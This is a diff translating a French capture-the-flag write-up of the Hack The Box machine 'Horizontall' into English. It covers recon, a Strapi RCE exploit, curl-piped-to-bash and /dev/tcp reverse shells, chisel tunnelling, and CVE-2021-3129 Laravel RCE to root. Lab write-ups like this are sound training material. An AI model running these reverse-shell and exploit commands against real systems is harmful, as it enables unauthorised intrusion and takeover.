@@ -35,21 +35,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (685).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/{F8743B9C-78DD-4FED-A991-88B0CB3EC642}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.105 -oG allPorts
@@ -57,9 +57,9 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.11.105 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{4D76E11D-61AB-4CF0-947F-6D4C0CFEDC14}.png" alt=""><figcaption></figcaption></figure>
 
-**Scan de la version des ports avec Nmap 22,80:**
+**Port version scan with Nmap 22.80:**
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.11.105 -oN targeted
@@ -67,7 +67,7 @@ nmap -sCV -p22,80 10.10.11.105 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/{B414F659-A6AD-44CF-97AC-85CBA1DD1DF8}.png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP
+To resolve domain names into IP addresses via DNS, insert the domain name associated with its IP address into the `/etc/hosts` file.
 
 <figure><img src="../../../.gitbook/assets/{88BCB75C-2ABD-4AAC-A7A2-1577D818D959}.png" alt=""><figcaption></figcaption></figure>
 
@@ -77,17 +77,17 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 ### Fuzzing Sous-Domaines (gobuster)
 
-Nous lançons ensuite une recherche de sous-domaines avec **Gobuster** :
+We then launch a subdomain search with **Gobuster**:
 
 ```bash
 gobuster vhost -u http://horizontall.htb/ --append-domain -w /usr/share/SecLists/Discovery/DNS/subdomains-top1million-110000.txt -t 100
 ```
 
-Nous trouvons un sous-domaine intéressant : **api-prod.horizontall.htb**.
+We find an interesting subdomain: **api-prod.horizontall.htb**.
 
 <figure><img src="../../../.gitbook/assets/{8EA030E8-24C6-480D-A1E6-E4DEDC54DC98}.png" alt=""><figcaption></figcaption></figure>
 
-Nous l'ajoutons à **/etc/hosts**
+We add it to **/etc/hosts**
 
 <figure><img src="../../../.gitbook/assets/{BD88A165-BF3F-437D-9AA3-F4F0E948460C}.png" alt=""><figcaption></figcaption></figure>
 
@@ -95,13 +95,13 @@ Nous l'ajoutons à **/etc/hosts**
 
 ### Fuzzing des Directoires API
 
-Nous effectuons une analyse des répertoires accessibles sur le sous-domaine API :
+We perform an analysis of the directories accessible on the API subdomain:
 
 ```
 gobuster dir -u http://api-prod.horizontall.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
 ```
 
-Nous trouvons :
+We find:
 
 * admin
 * users
@@ -115,7 +115,7 @@ gobuster dir -u http://api-prod.horizontall.htb/Users/ -w /usr/share/SecLists/Di
 
 ### Exploitation du CMS Strapi (RCE)
 
-Nous recherchons une vulnérabilité pour Strapi avec **searchsploit** :
+We are looking for a vulnerability for Strapi with **searchsploit**:
 
 ```
 searchsploit -m multiple/webapps/50239.py
@@ -123,7 +123,7 @@ searchsploit -m multiple/webapps/50239.py
 
 <figure><img src="../../../.gitbook/assets/{35D7BA0B-9172-4F74-B29D-74CA16E134E7}.png" alt=""><figcaption></figcaption></figure>
 
-Nous utilisons l'exploit :
+We use the exploit:
 
 ```bash
 python3 50239.py http://api-prod.horizontall.htb
@@ -131,7 +131,7 @@ python3 50239.py http://api-prod.horizontall.htb
 
 <figure><img src="../../../.gitbook/assets/{53021833-6E72-4A79-A8E6-2F19495ACFBD}.png" alt=""><figcaption></figcaption></figure>
 
-Cela nous fournit des identifiants administrateur
+This provides us with administrator credentials
 
 {% code overflow="wrap" %}
 ```javascript
@@ -143,35 +143,35 @@ Cela nous fournit des identifiants administrateur
 
 <figure><img src="../../../.gitbook/assets/{8742055F-D2C6-4EB1-93AC-AB361FE38CD5}.png" alt=""><figcaption></figcaption></figure>
 
-Nous récupérons un hash de mot de passe de l'user qui vient d'être créer :
+We retrieve a password hash of the user that has just been created:
 
 * admin
 * $2a$10$y5rS5PnHngnev02rnXIpF.a26DYsqCeSvPrLkKU1Go1Wp4.LTUhj6
 
 <figure><img src="../../../.gitbook/assets/{50627C1F-1605-4281-B461-EB4F33924607}.png" alt=""><figcaption></figcaption></figure>
 
-### Obtention d'un Shell Inversé
+### Obtaining a Reverse Shell
 
-Nous créons un **index.html** contenant un payload de reverse shell :
+We create an **index.html** containing a reverse shell payload:
 
 ```bash
 #!/bin/bash
 bash -i >& /dev/tcp/10.10.14.75/443 0>&1
 ```
 
-Nous lançons un serveur web :
+We launch a web server:
 
 ```bash
 python3 -m http.server 80
 ```
 
-Nous ouvrons une connexion d'écoute :
+We open a listening connection:
 
 ```bash
 nc -nlvp 443
 ```
 
-Puis nous exécutons le payload sur la cible :
+Then we execute the payload on the target:
 
 ```bash
 curl http://10.10.14.75:80 | bash
@@ -179,7 +179,7 @@ curl http://10.10.14.75:80 | bash
 
 <figure><img src="../../../.gitbook/assets/image (686).png" alt=""><figcaption></figcaption></figure>
 
-#### Nous stabilisons notre shell :
+#### We stabilize our shell:
 
 ```bash
 script /dev/null -c bash
@@ -198,7 +198,7 @@ stty rows 44 columns 184
 
 ## Privilege Escalation
 
-Nous avons ensuite listé les ports ouverts sur la machine cible pour vérifier la présence du port 8000 :
+We then listed the ports open on the target machine to check the presence of port 8000:
 
 ```bash
 netstat -tuln
@@ -206,23 +206,23 @@ netstat -tuln
 
 <figure><img src="../../../.gitbook/assets/image (681).png" alt=""><figcaption></figcaption></figure>
 
-Puis, nous avons utilisé `curl` pour tester l'accès au service sur le port 8000 :
+Then, we used `curl` to test access to the service on port 8000:
 
 ```bash
 curl 127.0.0.1:8000
 ```
 
-Nous avons alors observé la présence du CMS Laravel.
+We then observed the presence of the Laravel CMS.
 
 <figure><img src="../../../.gitbook/assets/image (682).png" alt=""><figcaption></figcaption></figure>
 
 ### Port Forwarding chisel port 8000
 
-Nous avons d'abord compilé Chisel sur notre machine locale :
+We first compiled Chisel on our local machine:
 
 {% embed url="https://github.com/jpillora/chisel" %}
 
-Ensuite, nous avons transféré l'exécutable Chisel vers la machine victime via un serveur HTTP Python3
+Then we transferred the Chisel executable to the victim machine via a Python3 HTTP server
 
 ```bash
 go build -ldflags "-s -w" .
@@ -231,7 +231,7 @@ upx chisel
 
 <figure><img src="../../../.gitbook/assets/image (683).png" alt=""><figcaption></figcaption></figure>
 
-Ensuite, nous avons transféré l'exécutable Chisel vers la machine victime via un serveur HTTP Python3
+Then we transferred the Chisel executable to the victim machine via a Python3 HTTP server
 
 ```bash
 python3 -m http.server 8080
@@ -240,13 +240,13 @@ wget http://10.10.14.75:8080/chisel
 
 <figure><img src="../../../.gitbook/assets/image (684).png" alt=""><figcaption></figcaption></figure>
 
-Sur notre machine, nous avons démarré le serveur Chisel :
+On our machine, we started the Chisel server:
 
 ```bash
 ./chisel server -p 9000 -reverse
 ```
 
-Puis, sur la machine victime, nous avons configuré le client Chisel pour rediriger le port 8000 vers notre machine locale :
+Then, on the victim machine, we configured the Chisel client to redirect port 8000 to our local machine:
 
 ```bash
 ./chisel client 10.10.14.75:9000 R:8000:127.0.0.1:8000
@@ -260,35 +260,35 @@ Puis, sur la machine victime, nous avons configuré le client Chisel pour rediri
 
 <figure><img src="../../../.gitbook/assets/image (678).png" alt=""><figcaption></figcaption></figure>
 
-#### Exécution de commandes arbitraires
+#### Executing arbitrary commands
 
-Nous exploitons la vulnérabilité CVE-2021-3129 pour exécuter des commandes arbitraires sur le serveur. Tout d'abord, nous testons l'exécution en lançant la commande `id` :
+We exploit the CVE-2021-3129 vulnerability to execute arbitrary commands on the server. First, we test the execution by issuing the `id` command:
 
 ```bash
 python3 CVE-2021-3129.py http://0.0.0.0:8000/ --cmd 'id'
 ```
 
-La sortie confirme que nous avons les privilèges root.
+The output confirms that we have root privileges.
 
 <figure><img src="../../../.gitbook/assets/{55509709-B678-488F-B911-350B40351CAE}.png" alt=""><figcaption></figcaption></figure>
 
 ### Flag root.txt :)
 
-Une fois l'accès confirmé, nous récupérons le flag en lisant le fichier `/root/root.txt` :
+Once access is confirmed, we retrieve the flag by reading the `/root/root.txt` file:
 
 ```bash
 python3 CVE-2021-3129.py http://0.0.0.0:8000/ --cmd 'cat /root/root.txt'
 ```
 
-### Obtention d'un accès interactif (Reverse Shell)
+### Obtaining Interactive Access (Reverse Shell)
 
-Pour obtenir un shell interactif, nous configurons un listener sur le port 443 :
+To obtain an interactive shell, we configure a listener on port 443:
 
 ```bash
 nc -nvlp 443
 ```
 
-Ensuite, nous exécutons une reverse shell sur la cible en utilisant l'exploit :
+Next, we reverse shell the target using the exploit:
 
 {% code overflow="wrap" %}
 ```bash
@@ -296,7 +296,7 @@ python3 CVE-2021-3129.py http://0.0.0.0:8000/ --cmd 'bash -c "bash -i >&/dev/tcp
 ```
 {% endcode %}
 
-Nous obtenons alors un accès root sur la machine cible.
+We then gain root access on the target machine.
 
 <figure><img src="../../../.gitbook/assets/{7D8A6B14-4811-4503-AB7E-6CCAA2692F23}.png" alt=""><figcaption></figcaption></figure>
 
